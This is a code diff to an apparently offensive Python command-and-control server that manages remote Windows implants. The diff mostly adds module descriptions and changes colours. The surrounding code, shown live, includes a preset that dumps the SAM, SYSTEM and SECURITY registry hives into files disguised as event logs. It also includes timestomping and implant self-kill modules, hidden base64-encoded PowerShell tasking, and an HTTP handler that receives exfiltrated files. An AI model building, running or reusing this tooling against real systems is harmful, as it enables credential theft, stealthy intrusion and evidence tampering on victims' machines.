@@ -45,6 +45,13 @@ PROMPT_TEXT = "trap ► "
 PROMPT_STYLE = "grey50"
 MODULES = {}
 
+MODULE_DESC = {
+    'pipes':     'exec via cmd and capture output',
+    'kill':      'commit suicide',
+    'dumphives': 'dump registry hives',
+    'stomp':     'timestomp preset paths',
+}
+
 PRESETS = {
     'ppid': 'powershell -nop -c "$a=Get-CimInstance Win32_Process;$m=$a|?{$_.ProcessId -eq $PID};$c=$a|?{$_.ProcessId -eq $m.ParentProcessId};$h=$a|?{$_.ProcessId -eq $c.ParentProcessId};$h.Name+\' PID:\'+[string]$h.ProcessId"',
     'info': 'hostname & whoami & systeminfo | findstr /B /C:"OS Name" /C:"OS Version" /C:"System Type" /C:"System Locale"',
@@ -66,7 +73,7 @@ PRESETS = {
 
     'list:group':'net localgroup',
     
-    'dump:hives':'(if exist "C:\\ProgramData\\Events" rmdir /s /q "C:\\ProgramData\\Events") & mkdir "C:\\ProgramData\\Events" & reg save hklm\\sam C:\\ProgramData\\Events\\Jobs.evt /y & reg save hklm\\system C:\\ProgramData\\Events\\Logs.evt /y & reg save hklm\\security C:\\ProgramData\\Events\\Errors.evt /y',
+    'man:dumphives':'(if exist "C:\\ProgramData\\Events" rmdir /s /q "C:\\ProgramData\\Events") & mkdir "C:\\ProgramData\\Events" & reg save hklm\\sam C:\\ProgramData\\Events\\Jobs.evt /y & reg save hklm\\system C:\\ProgramData\\Events\\Logs.evt /y & reg save hklm\\security C:\\ProgramData\\Events\\Errors.evt /y',
     
     'clean:events':'if exist "C:\\ProgramData\\Events" rmdir /s /q "C:\\ProgramData\\Events"',
 }
@@ -242,7 +249,7 @@ class C2Handler(http.server.SimpleHTTPRequestHandler):
                 with open(file_path, "wb") as f:
                     f.write(file_data)
                     
-                log(f"[sky_blue2][⊹] Downloaded: {file_name} -> {file_path}[/sky_blue2]")
+                log(f"[grey58][⊹] Downloaded: {file_name} -> {file_path}[/grey58]")
                 
                 self.send_response(200)
                 self.send_header('Content-Type', 'text/plain')
@@ -290,7 +297,7 @@ class C2Handler(http.server.SimpleHTTPRequestHandler):
     def log_message(self, format, *args):
         pass
 
-COMMANDS = ['mice', 'sessions', 'use', 'back', 'mode', 'modules', 'task', 'download', 'help', 'q']
+COMMANDS = ['mice', 'sessions', 'use', 'back', 'modules', 'task', 'download', 'help', 'q']
 
 class MouseLexer(Lexer):
     def lex_document(self, document):
@@ -403,9 +410,11 @@ def command_input_thread():
                     table.add_column("Module", style="sky_blue2")
                     table.add_column("File", style="grey74")
                     table.add_column("Size", style="grey58", justify="right")
+                    table.add_column("Description", style="grey74")
                     for name, path in sorted(MODULES.items()):
                         sz = os.path.getsize(path)
-                        table.add_row(name, os.path.basename(path), f"{sz} bytes")
+                        desc = MODULE_DESC.get(name, '')
+                        table.add_row(name, os.path.basename(path), f"{sz} bytes", desc)
                     console.print(table)
                 continue
 
@@ -442,7 +451,7 @@ def command_input_thread():
             session = SESSIONS[CURRENT_SESSION_ID]
 
             if base_cmd in MODULES:
-                if base_cmd in session.loaded_modules or (base_cmd == 'pipes' and session.cmd_capable):
+                if base_cmd == 'pipes' and (base_cmd in session.loaded_modules or session.cmd_capable):
                     console.print(f"[grey50][*] {base_cmd} already loaded[/grey50]")
                 else:
                     mod_path = MODULES[base_cmd]
@@ -482,7 +491,7 @@ def command_input_thread():
                     encoded_cmd = base64.b64encode(raw_ps.encode('utf-16le')).decode('utf-8')
                     ps_cmd = f'powershell -nop -w hidden -enc {encoded_cmd}'
                     session.cmd_queue.append(ps_cmd)
-                    console.print(f"[𝒊] Queued download: {remote_path}", style="sky_blue2")
+                    console.print(f"[𝒊] Queued download: {remote_path}", style="grey58")
                 else:
                     console.print("[-] Usage: download <remote_path>", style="red")
 
